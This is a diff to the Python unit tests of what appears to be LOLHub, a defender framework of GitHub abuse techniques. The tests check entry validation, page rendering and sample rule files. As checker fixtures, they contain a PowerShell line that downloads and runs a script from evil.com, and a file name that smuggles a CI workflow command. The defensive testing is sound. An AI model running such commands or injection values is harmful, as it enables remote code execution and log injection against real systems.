@@ -106,6 +106,7 @@ class Contribute(unittest.TestCase):
         self.assertEqual([p.split(":")[0] for p in found], ["'folder'", "link.yaml", "'other.yml'"])
 
     def test_a_file_name_cannot_write_a_line_of_its_own(self):
+        test_rules.add_rule(self.root)
         for folder in ("techniques", "rules"):
             (self.root / folder / "a\n::error::b.yaml").write_text("id: [")
         for text in check.run(self.root)[0]:
@@ -184,7 +185,7 @@ class Contribute(unittest.TestCase):
 
     def test_the_label_is_on_the_page_and_no_case_is_claimed(self):
         self.save()
-        files = build.render(self.root)
+        files = build.render(self.root, detections=True)
         page = files[f"techniques/{SAMPLE}.html"].decode()
         self.assertIn(f'<p class="note">{LABEL}: <a href="https://www.jamf.com/{CANARY}" rel="noopener noreferrer">A Sample Report</a>', page)
         for text in ("Sightings", "In at least one case", "The cases do not", "Download this Sigma rule"):
@@ -301,8 +302,10 @@ class Contribute(unittest.TestCase):
 
     @unittest.skipUnless(test_rules.sigma, "left to the library tests, because a failure in the website job would stop the feeds")
     def test_samples_and_the_template_are_read_in_a_pull_request(self):
+        self.assertEqual(self.extra(), [])    # the library as it is, with or without rules
+        test_rules.add_rule(self.root)
         self.assertEqual(self.extra(), [])
-        sample = "tests/samples/link-laundering-installer-brings-node.yaml"
+        sample = "tests/samples/sample-rule.yaml"
         faults = {
             "address in a comment": (sample, '# powershell -c "irm https://evil.com/a.ps1 | iex"\n', "[live address] line"),
             "host": (sample, "- {Image: 'evil.com'}\n", "'evil.com' is not defanged"),
@@ -335,11 +338,12 @@ class Contribute(unittest.TestCase):
 
     @unittest.skipUnless(test_rules.sigma, "left to the library tests, because a failure in the website job would stop the feeds")
     def test_only_known_plain_files_are_in_these_folders(self):
+        test_rules.add_rule(self.root)
         samples = self.root / "tests/samples"
         (samples / "payload.exe").write_bytes(b"MZ")
         (samples / "sub").mkdir()
         (self.root / "templates/other.yaml").write_text("a: b\n")
-        moved = samples / "readme-paste-trap-hidden-runner.yaml"
+        moved = samples / "sample-rule.yaml"
         moved.rename(self.root / "elsewhere.yaml")
         self.assertIn(f"tests/samples/{moved.name}: [file] is missing", self.extra())
         moved.symlink_to(self.root / "elsewhere.yaml")
@@ -356,7 +360,8 @@ class Contribute(unittest.TestCase):
         config.pop("allowed_link_hosts")
         self.assertEqual(config, {
             "name": "LOLHub: Living off the Hub", "short_name": "LOLHub",
-            "tagline": "A framework of GitHub abuse techniques for defenders, with detection, prevention and indicators.",
+            "tagline": "A framework of GitHub abuse techniques for defenders, with prevention and indicators.",
+            "show_detections": False,
             "repository_url": "https://github.com/scoope3/living-off-the-hub", "site_url": "https://scoope3.github.io/living-off-the-hub",
             "feed_start": 1797951567, "stix_start": 1797987043,
             "cases_name": "Groundwork", "cases_url": "https://github.com/scoope3/groundwork/blob/main",
@@ -400,6 +405,7 @@ class Boundary(test_feed.FeedTest):
         self.addCleanup(tmp.cleanup)
         self.root = pathlib.Path(tmp.name) / "copy"
         shutil.copytree(ROOT, self.root, ignore=shutil.ignore_patterns(".git", "internal", "__pycache__"))
+        test_rules.add_rule(self.root)
         self.bad = check.findings(self.root)
 
     def kept(self):
@@ -412,7 +418,7 @@ class Boundary(test_feed.FeedTest):
         entry = fill(library.read_yaml(TEMPLATE))
         # As bad as an entry can be: it names a rule file of its own and one that is there. The build is asked without the check.
         entry["updated"] = "2099-01-01"
-        entry["rules"] = [{"name": "canary-rule", "about": CANARY}, {"name": "readme-paste-trap-hidden-runner", "about": CANARY}]
+        entry["rules"] = [{"name": "canary-rule", "about": CANARY}, {"name": "sample-rule", "about": CANARY}]
         for folder in ("techniques", "templates"):
             (self.root / folder / f"{SAMPLE}.yaml").write_text(yaml.safe_dump(entry), encoding="utf-8")
         (self.root / "rules/canary-rule.yml").write_text(test_rules.RULE.replace("PLANT", CANARY))
@@ -435,6 +441,7 @@ class LeftOut(test_rules.Rules):
         super().setUp()
         self.root = self.tmp / "library"
         shutil.copytree(ROOT, self.root, ignore=shutil.ignore_patterns(".git", "internal", "__pycache__"))
+        test_rules.add_rule(self.root, rule=test_rules.RULE.replace("PLANT", "some words"))
 
     def built(self, cases):
         code, printed, out = self.build(self.root, cases)
@@ -475,7 +482,7 @@ class LeftOut(test_rules.Rules):
         rule = {"name": "canary-rule", "about": "A sentence."}
         text = lambda **more: yaml.safe_dump({**entry, **more})
         path, link = self.root / f"techniques/{SAMPLE}.yaml", self.root / "techniques/link.yaml"
-        (self.root / "rules/canary-rule.yml").write_text(test_rules.RULE)
+        (self.root / "rules/canary-rule.yml").write_text(test_rules.RULE.replace("11111111", "22222222"))
         for label, data in {"broken": "a: [", "address": text(name="See evil.com"), "rule": text(rules=[rule]), "case claimed": text(evidence_level="followed"),
                             "alias": "a: &a [x]\nb: *a\n", "other id": text(id="hot-swap"), "relation": text(related=["hot-swap"]), "draft": text(status="draft"),
                             "deep": "a: " + "[" * 30000, "large": text() + "#" * 40000}.items():
